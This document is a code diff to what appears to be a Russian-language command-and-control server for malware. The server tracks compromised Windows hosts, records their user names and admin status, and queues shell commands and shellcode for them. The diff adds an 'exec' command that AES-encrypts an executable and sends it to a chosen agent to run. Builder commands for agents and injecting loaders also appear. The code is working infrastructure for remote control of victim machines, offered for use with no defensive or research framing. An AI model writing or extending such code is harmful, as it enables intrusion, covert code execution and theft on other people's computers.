@@ -123,14 +123,26 @@ def db_agent_create(agent_id: str, info: dict, ip: str):
     with db_lock, db_connect() as conn:
         conn.execute(
             "INSERT INTO agents (id, info, created, last_seen, ip) VALUES (?, ?, ?, ?, ?)",
-            (agent_id, json.dumps(info), now, now, ip)
+            (agent_id, json.dumps(info or {}), now, now, ip)
         )
 
+# FIX: мержим info с уже сохранённым, не затираем пустым dict
 def db_agent_update(agent_id: str, info: dict = None, ip: str = None):
     now = int(time.time())
     with db_lock, db_connect() as conn:
-        if info is not None:
-            conn.execute("UPDATE agents SET info = ?, last_seen = ? WHERE id = ?", (json.dumps(info), now, agent_id))
+        if info:
+            row = conn.execute("SELECT info FROM agents WHERE id = ?", (agent_id,)).fetchone()
+            old = {}
+            if row and row['info']:
+                try:
+                    old = json.loads(row['info'])
+                except Exception:
+                    old = {}
+            old.update(info)
+            conn.execute(
+                "UPDATE agents SET info = ?, last_seen = ?, ip = COALESCE(?, ip) WHERE id = ?",
+                (json.dumps(old), now, ip, agent_id)
+            )
         elif ip is not None:
             conn.execute("UPDATE agents SET last_seen = ?, ip = ? WHERE id = ?", (now, ip, agent_id))
         else:
@@ -141,7 +153,7 @@ def db_agents_list() -> list:
         rows = conn.execute("SELECT * FROM agents ORDER BY last_seen DESC").fetchall()
         return [{
             'id':        r['id'],
-            'info':      json.loads(r['info']),
+            'info':      json.loads(r['info']) if r['info'] else {},
             'created':   r['created'],
             'last_seen': r['last_seen'],
             'ip':        r['ip'] if r['ip'] else '?'
@@ -440,22 +452,55 @@ def stage_exe():
     return Response(resp, mimetype='text/html')
 
 
-# --- ИСПРАВЛЕННЫЙ ЭНДПОИНТ ДЛЯ КАРТИНКИ ---
 @app.route('/test.jpg', methods=['GET', 'POST'])
 def get_image():
     ip = request.remote_addr or '?'
     if not os.path.exists(IMAGE_FILE):
         c_err(f'image: file not found: {IMAGE_FILE}')
         return Response('Not Found', status=404, mimetype='text/html')
-    
+
     c_info(f'image: sent {IMAGE_FILE} to {ip}')
     return send_file(IMAGE_FILE, mimetype='image/jpeg')
-# -------------------------------------------
 
 
 @app.route('/', methods=['GET'])
 def index():
     return '<html><body>It works!</body></html>'
+
+
+# FIX: собираем info_data из тех полей, которые реально шлёт агент
+# (RegisterAgent пишет их на верхнем уровне: ComputerName, UserName, IsAdministrator, version)
+def _extract_info(data: dict) -> dict:
+    info = {}
+
+    # вариант 1: агент шлёт плоско (как сейчас в RegisterAgent)
+    if data.get('ComputerName') is not None:
+        info['host'] = data.get('ComputerName')
+    if data.get('UserName') is not None:
+        info['user'] = data.get('UserName')
+    if data.get('IsAdministrator') is not None:
+        info['admin'] = 1 if data.get('IsAdministrator') else 0
+    if data.get('version') is not None:
+        info['version'] = data.get('version')
+
+    # вариант 2: агент когда-нибудь начнёт слать вложенный info{}
+    nested = data.get('info')
+    if isinstance(nested, dict):
+        # нормализуем ключи: host/user/admin/version
+        if 'host' in nested:    info['host']    = nested['host']
+        if 'user' in nested:    info['user']    = nested['user']
+        if 'admin' in nested:   info['admin']   = 1 if nested['admin'] else 0
+        if 'version' in nested: info['version'] = nested['version']
+        # fallback: если пришли старые ключи
+        if 'ComputerName' in nested and 'host' not in info:
+            info['host'] = nested['ComputerName']
+        if 'UserName' in nested and 'user' not in info:
+            info['user'] = nested['UserName']
+        if 'IsAdministrator' in nested and 'admin' not in info:
+            info['admin'] = 1 if nested['IsAdministrator'] else 0
+
+    return info
+
 
 @app.route('/register', methods=['POST'])
 def registration():
@@ -480,8 +525,17 @@ def registration():
     else:
         c_info(f'Переподключился: {agent_id} from {ip}')
 
-    info_data = data.get('info', {})
-    db_agent_update(agent_id, info_data, ip)
+    # FIX: собираем и мержим info
+    info_data = _extract_info(data)
+    if info_data:
+        db_agent_update(agent_id, info_data, ip)
+        c_info(f'  info: host={info_data.get("host","?")} '
+               f'user={info_data.get("user","?")} '
+               f'admin={info_data.get("admin",0)} '
+               f'ver={info_data.get("version","?")}')
+    else:
+        db_agent_update(agent_id, None, ip)
+        c_warn('  info пустой — агент не прислал данные о системе')
 
     resp = encode_payload({
         'status': 'ok',
@@ -492,6 +546,7 @@ def registration():
         }
     })
     return Response(resp, mimetype='text/html')
+
 
 @app.route('/beacon', methods=['POST'])
 def beacon():
@@ -532,6 +587,7 @@ def beacon():
     resp = encode_payload({'tasks': tasks})
     return Response(resp, mimetype='text/html')
 
+
 @app.route('/result', methods=['POST'])
 def result():
     raw = request.get_data(as_text=True)
@@ -552,6 +608,7 @@ def result():
     resp = encode_payload({'status': 'ok'})
     return Response(resp, mimetype='text/html')
 
+
 def find_agent_by_prefix(prefix: str):
     if len(prefix) >= 36:
         return prefix
@@ -560,6 +617,7 @@ def find_agent_by_prefix(prefix: str):
     if len(matches) == 1:
         return matches[0]['id']
     return None
+
 
 def run_listener(h, p, n, listener_id):
     try:
@@ -575,6 +633,7 @@ def run_listener(h, p, n, listener_id):
     except Exception as e:
         c_err(f'Листенер "{n}" (порт {p}) упал: {e}')
         db_listener_update_status(listener_id, 'stopped')
+
 
 def restore_listeners():
     listeners = db_listeners_list()
@@ -593,6 +652,32 @@ def restore_listeners():
         ).start()
 
     c_ok(f'Восстановление листенеров запущено: {len(listeners)} шт.')
+
+
+def _print_agent_row(a):
+    age  = int(time.time()) - a['last_seen']
+    info = a['info'] or {}
+    host = info.get('host', '?')
+    user = info.get('user', '?')
+    adm  = int(info.get('admin', 0))
+    ver  = info.get('version', '?')
+
+    color = C.GREEN if age < 60 else (C.YELLOW if age < 300 else C.RED)
+    adm_str = 'YES' if adm else 'no'
+
+    # ANSI ломает выравнивание, поэтому красим целые поля, а ширину считаем по «сырому» тексту
+    host_s = str(host)[:20].ljust(20)
+    user_s = str(user)[:18].ljust(18)
+    ver_s  = str(ver)[:14].ljust(14)
+
+    print(f'  {C.CYAN}{a["id"]}{C.RESET} '
+          f'{C.WHITE}{a["ip"]:<16}{C.RESET} '
+          f'{C.WHITE}{host_s}{C.RESET} '
+          f'{C.WHITE}{user_s}{C.RESET} '
+          f'{C.RED if adm else C.GREY}{adm_str:<5}{C.RESET} '
+          f'{C.GREY}{ver_s}{C.RESET} '
+          f'{color}{age:>5}s{C.RESET}')
+
 
 def operator_console():
     global g_active_servers, g_builds
@@ -616,14 +701,10 @@ def operator_console():
             if not agents:
                 c_warn('нет агентов')
                 continue
-            print(f'  {C.BOLD}{C.WHITE}{"ID":<38} {"IP":<16} {"HOST\\USER":<25} {"AGE":>6}{C.RESET}')
-            print(f'  {C.GREY}{"-"*90}{C.RESET}')
+            print(f'  {C.BOLD}{C.WHITE}{"ID":<38} {"IP":<16} {"HOST":<20} {"USER":<18} {"ADMIN":<5} {"VER":<14} {"AGE":>6}{C.RESET}')
+            print(f'  {C.GREY}{"-"*130}{C.RESET}')
             for a in agents:
-                age = int(time.time()) - a['last_seen']
-                host = a['info'].get('host', '?')
-                user = a['info'].get('user', '?')
-                color = C.GREEN if age < 60 else (C.YELLOW if age < 300 else C.RED)
-                print(f'  {C.CYAN}{a["id"]}{C.RESET} {C.WHITE}{a["ip"]:<16}{C.RESET} {C.WHITE}{host}\\{user:<15}{C.RESET} {color}{age:>5}s{C.RESET}')
+                _print_agent_row(a)
 
         elif cmd == 'shell':
             agents = db_agents_list()
@@ -704,6 +785,56 @@ def operator_console():
             except Exception as e:
                 c_err(f'ошибка: {e}')
 
+        elif cmd.startswith('exec '):
+            parts = cmd.split(' ', 2)
+            if len(parts) < 3:
+                c_warn('usage: exec <id> <file.exe>')
+                continue
+            aid_arg = parts[1]
+            exe_file = parts[2]
+            aid = find_agent_by_prefix(aid_arg)
+            if not aid:
+                c_err(f'агент не найден: {aid_arg}')
+                continue
+            if not db_agent_exists(aid):
+                c_err(f'неизвестный агент: {aid}')
+                continue
+            if not os.path.exists(exe_file):
+                c_err(f'файл не найден: {exe_file}')
+                continue
+            try:
+                with open(exe_file, 'rb') as f:
+                    exe_data = f.read()
+            except Exception as e:
+                c_err(f'ошибка чтения: {e}')
+                continue
+            if len(exe_data) < 0x40:
+                c_err('файл слишком мал (не PE?)')
+                continue
+            if exe_data[:2] != b'MZ':
+                c_warn('файл не начинается с MZ — возможно, не PE')
+
+            try:
+                aes_key = os.urandom(32)
+                aes_iv  = os.urandom(16)
+                cipher = AES.new(aes_key, AES.MODE_CBC, aes_iv)
+                encrypted = cipher.encrypt(pad(exe_data, AES.block_size))
+                key_b64  = base64.b64encode(aes_key).decode('ascii')
+                iv_b64   = base64.b64encode(aes_iv).decode('ascii')
+                blob_b64 = base64.b64encode(encrypted).decode('ascii')
+                db_task_add(aid, {
+                    'shellcode': {
+                        'key':  key_b64,
+                        'iv':   iv_b64,
+                        'blob': blob_b64,
+                    }
+                })
+                c_task(f'EXE-задача поставлена для {aid[:8]}...')
+                print(f'    {C.GREY}file: {exe_file} ({len(exe_data)} bytes){C.RESET}')
+                print(f'    {C.GREY}encrypted: {len(encrypted)} bytes{C.RESET}')
+            except Exception as e:
+                c_err(f'ошибка: {e}')
+
         elif cmd.startswith('exit '):
             aid_arg = cmd.split(' ', 1)[1].strip()
             aid = find_agent_by_prefix(aid_arg)
@@ -722,6 +853,13 @@ def operator_console():
             if not aid:
                 c_err(f'агент не найден: {aid_arg}')
                 continue
+            agent = next((a for a in db_agents_list() if a['id'] == aid), None)
+            if agent:
+                info = agent['info'] or {}
+                print(f'  {C.GREY}host={info.get("host","?")} '
+                      f'user={info.get("user","?")} '
+                      f'admin={info.get("admin",0)} '
+                      f'ver={info.get("version","?")}{C.RESET}')
             results = db_results_get(aid)
             if not results:
                 c_warn('нет результатов')
@@ -729,6 +867,27 @@ def operator_console():
             for r in results:
                 ts = time.strftime('%H:%M:%S', time.localtime(r['ts']))
                 print(f'  {C.GREY}[{ts}]{C.RESET} {r["output"]}')
+
+        elif cmd.startswith('info '):
+            aid_arg = cmd.split(' ', 1)[1]
+            aid = find_agent_by_prefix(aid_arg)
+            if not aid:
+                c_err(f'агент не найден: {aid_arg}')
+                continue
+            agent = next((a for a in db_agents_list() if a['id'] == aid), None)
+            if not agent:
+                c_err(f'неизвестный агент: {aid}')
+                continue
+            info = agent['info'] or {}
+            print(f'  {C.BOLD}{C.WHITE}Agent info{C.RESET}')
+            print(f'  {C.CYAN}id       {C.RESET}: {agent["id"]}')
+            print(f'  {C.CYAN}ip       {C.RESET}: {agent["ip"]}')
+            print(f'  {C.CYAN}host     {C.RESET}: {info.get("host","?")}')
+            print(f'  {C.CYAN}user     {C.RESET}: {info.get("user","?")}')
+            print(f'  {C.CYAN}admin    {C.RESET}: {info.get("admin",0)}')
+            print(f'  {C.CYAN}version  {C.RESET}: {info.get("version","?")}')
+            print(f'  {C.CYAN}created  {C.RESET}: {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(agent["created"]))}')
+            print(f'  {C.CYAN}last_seen{C.RESET}: {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(agent["last_seen"]))}')
 
         elif cmd.startswith('del '):
             aid_arg = cmd.split(' ', 1)[1]
@@ -776,7 +935,7 @@ def operator_console():
                 c_warn('usage: listener create <name> <host> <port>')
                 continue
             name, host, port_str = parts[2], parts[3], parts[4]
-            
+
             try:
                 port = int(port_str)
             except ValueError:
@@ -806,12 +965,12 @@ def operator_console():
                 continue
             lhost, lport, name = parts[2], parts[3], parts[4]
             c_info(f'Сборка агента: C2={lhost}:{lport}, Name={name}')
-            
+
             agent_dir = os.path.expanduser("~/c2/agent")
             script_path = os.path.join(agent_dir, "build_agent.sh")
-            
+
             try:
-                res = subprocess.run([script_path, lhost, lport, name], 
+                res = subprocess.run([script_path, lhost, lport, name],
                                      cwd=agent_dir, capture_output=True, text=True)
                 if res.returncode == 0:
                     c_ok(f'Агент {name}.exe успешно собран!')
@@ -829,14 +988,14 @@ def operator_console():
                 continue
             mode, lhost, lport = parts[2], parts[3], parts[4]
             target = parts[5] if len(parts) > 5 else "C:\\\\Windows\\\\System32\\\\notepad.exe"
-            
+
             c_info(f'Сборка лоадера: Mode={mode}, C2={lhost}:{lport}')
-            
+
             loader_dir = os.path.expanduser("~/c2/loader")
             script_path = os.path.join(loader_dir, "build_loader.sh")
-            
+
             try:
-                res = subprocess.run([script_path, "exe", mode, lhost, lport, target], 
+                res = subprocess.run([script_path, "exe", mode, lhost, lport, target],
                                      cwd=loader_dir, capture_output=True, text=True)
                 if res.returncode == 0:
                     c_ok(f'Лоадер (EXE) успешно собран!')
@@ -853,14 +1012,17 @@ def operator_console():
                 continue
             for b in g_builds:
                 print(f'  {C.GREEN}[OK]{C.RESET} {b}')
+
         elif cmd == 'help':
             print(f'''
   {C.BOLD}{C.WHITE}Основные команды:{C.RESET}
-  {C.CYAN}list{C.RESET}                       — список агентов
+  {C.CYAN}list{C.RESET}                       — список агентов (ID, IP, HOST, USER, ADMIN, VER, AGE)
+  {C.CYAN}info <id>{C.RESET}                  — полная инфа по агенту
   {C.CYAN}shell{C.RESET}                      — shell-задача БЕЗ параметров (всем)
   {C.CYAN}shell <id>{C.RESET}                 — shell-задача БЕЗ параметров (одному)
   {C.CYAN}task <id> <cmd>{C.RESET}            — shell-задача С командой
   {C.CYAN}shellcode <id> <file.bin>{C.RESET}  — выполнить шеллкод в памяти (AES)
+  {C.CYAN}exec <id> <file.exe>{C.RESET}       — зашифровать EXE (AES-CBC) и отправить агенту
   {C.CYAN}exit <id>{C.RESET}                  — остановить агента
   {C.CYAN}results <id>{C.RESET}               — показать результаты
   {C.CYAN}del <id>{C.RESET}                   — удалить агента
@@ -875,7 +1037,6 @@ def operator_console():
   {C.CYAN}builds{C.RESET}                     — история сборок в сессии
 
   {C.CYAN}exit{C.RESET}                       — выйти из консоли
-                 
 ''')
         else:
             c_err(f'неизвестная команда: {cmd} (help — справка)')
@@ -890,6 +1051,7 @@ def auto_cleanup_thread():
         except Exception as e:
             c_err(f'Auto-cleanup error: {e}')
 
+
 def banner():
     print(f'''
 {C.CYAN}{C.BOLD}  ╔══════════════════════════════════════════╗
@@ -898,8 +1060,10 @@ def banner():
   ╚══════════════════════════════════════════╝{C.RESET}
 ''')
 
+
 def ignore_sigint(sig, frame):
     pass
+
 
 if __name__ == '__main__':
     signal.signal(signal.SIGINT, ignore_sigint)
@@ -924,13 +1088,13 @@ if __name__ == '__main__':
 
     logging.getLogger('werkzeug').setLevel(logging.ERROR)
 
-    c_ok(f'C2 сервер запущен на 0.0.0.0:{8443 if USE_HTTPS else 8081} ({ "HTTPS" if USE_HTTPS else "HTTP" })')    
+    c_ok(f'C2 сервер запущен на 0.0.0.0:{8443 if USE_HTTPS else 8081} ({ "HTTPS" if USE_HTTPS else "HTTP" })')
     print(f'{C.GREY}  (Ctrl+C игнорируется, выход — команда {C.CYAN}exit{C.GREY}){C.RESET}')
     print()
     try:
         if USE_HTTPS:
             app.run(host='0.0.0.0', port=8443, debug=False, threaded=True,
-                ssl_context=(CERT_FILE, KEY_FILE))
+                    ssl_context=(CERT_FILE, KEY_FILE))
         else:
             app.run(host='0.0.0.0', port=8081, debug=False, threaded=True)
     except KeyboardInterrupt:
